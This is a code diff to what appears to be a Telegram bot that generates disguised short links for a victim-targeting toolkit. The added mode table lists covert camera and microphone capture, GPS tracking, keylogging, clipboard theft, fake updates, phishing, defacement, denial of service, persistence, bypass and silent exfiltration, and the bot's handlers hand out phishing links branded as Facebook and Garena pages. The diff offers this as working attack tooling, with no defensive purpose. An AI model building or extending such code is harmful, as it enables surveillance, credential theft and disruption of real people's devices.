@@ -17,9 +17,6 @@ function genCode(n = 6) {
   for (let i = 0; i < n; i++) s += abc[Math.floor(Math.random() * abc.length)];
   return s;
 }
-function encPayload(obj) {
-  return Buffer.from(JSON.stringify(obj), 'utf8').toString('base64url');
-}
 
 // ─────────────── ASSETS ───────────────
 const assets = { photo: [], video: [], social: [] };
@@ -38,21 +35,48 @@ function saveAssets() {
   try { fs.writeFileSync(ASSET_FILE, JSON.stringify(assets)); } catch (e) {}
 }
 
+// ─────────────── MODE SHORT CODES ───────────────
+const MODE_CODE = {
+  cam_front: 'c1', cam_back: 'c2',
+  vid_front: 'v1', vid_back: 'v2',
+  mic: 'm', loc_gps: 'g', gallery: 'gl', screen: 'sc',
+  screenrec: 'sr', keylog: 'k', clipboard: 'cb',
+  network: 'nw', battery: 'bt', fakeupdate: 'fu',
+  massfile: 'mf', phish: 'ph', panic: 'pn', volume: 'vl',
+  deface: 'df', contact: 'ct', notif: 'nt', dos: 'ds',
+  fs: 'fs', king_persist: 'kp', king_auto: 'ka',
+  king_bypass: 'kb', silent_exfil: 'se', silent_stealth: 'ss',
+  override_crash: 'oc', override_siren: 'os', override_volmax: 'ov',
+  override_freeze: 'of', override_combo: 'ocb', override_persist: 'op',
+  cpucheck: 'cc'
+};
+
+function shortMode(mode) {
+  if (MODE_CODE[mode]) return MODE_CODE[mode];
+  const m = String(mode || '').match(/^([a-z_]+)_(\d+)$/);
+  if (m) {
+    const base = MODE_CODE[m[1]] || m[1].replace(/_/g, '');
+    return `${base}${m[2]}`;
+  }
+  return String(mode || 'default').slice(0, 6);
+}
+
 // ─────────────── SHORT-LINK STORE ───────────────
 const shortStore = globalThis.__SHORT_STORE || (globalThis.__SHORT_STORE = new Map());
 
 function buildShortUrl(token, mode, asset = null) {
-  const payload = { m: mode };
-  if (asset) {
-    payload.a = { t: asset.type, u: asset.url };
-    if (asset.platform) payload.a.p = asset.platform;
-  }
-  const enc = encPayload(payload);
-  const t = token.length > 8 ? token.slice(0, 8) : token;
-
   const code = genCode(6);
-  shortStore.set(code, { mode, asset, token, ts: Date.now() });
+  shortStore.set(code, { mode, asset: asset || null, token, ts: Date.now() });
 
+  const sm = shortMode(mode);
+  let atag = '';
+  if (asset) {
+    atag = asset.type === 'photo' ? 'p' : asset.type === 'video' ? 'v' : 's';
+  }
+  const payload = `${sm}.${atag}`;
+  const enc = Buffer.from(payload, 'utf8').toString('base64url');
+
+  const t = token.length > 8 ? token.slice(0, 8) : token;
   return `${DOMAIN}/r/${code}?t=${t}#${enc}`;
 }
 
@@ -209,7 +233,6 @@ bot.on('callback_query', async (ctx) => {
   if (action === 'ask_screenrec') { userStates[chatId] = 'screenrec'; return ctx.reply('⏳ BG Screen Rec duration (sec, max 300):'); }
   if (action === 'ask_cpucheck')  { userStates[chatId] = 'cpucheck';  return ctx.reply('⏳ CPU stress rounds (1-15):'); }
 
-  // Phishing — random /v/xxxx
   if (action === 'direct_fb')     return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/8k2m\``, { parse_mode: 'Markdown' });
   if (action === 'direct_fb2')    return ctx.reply(`🛡️ *Link:*\n\`${DOMAIN}/v/3x9q\``, { parse_mode: 'Markdown' });
   if (action === 'direct_garena') return ctx.reply(`🎮 *Link:*\n\`${DOMAIN}/v/7t4v\``, { parse_mode: 'Markdown' });
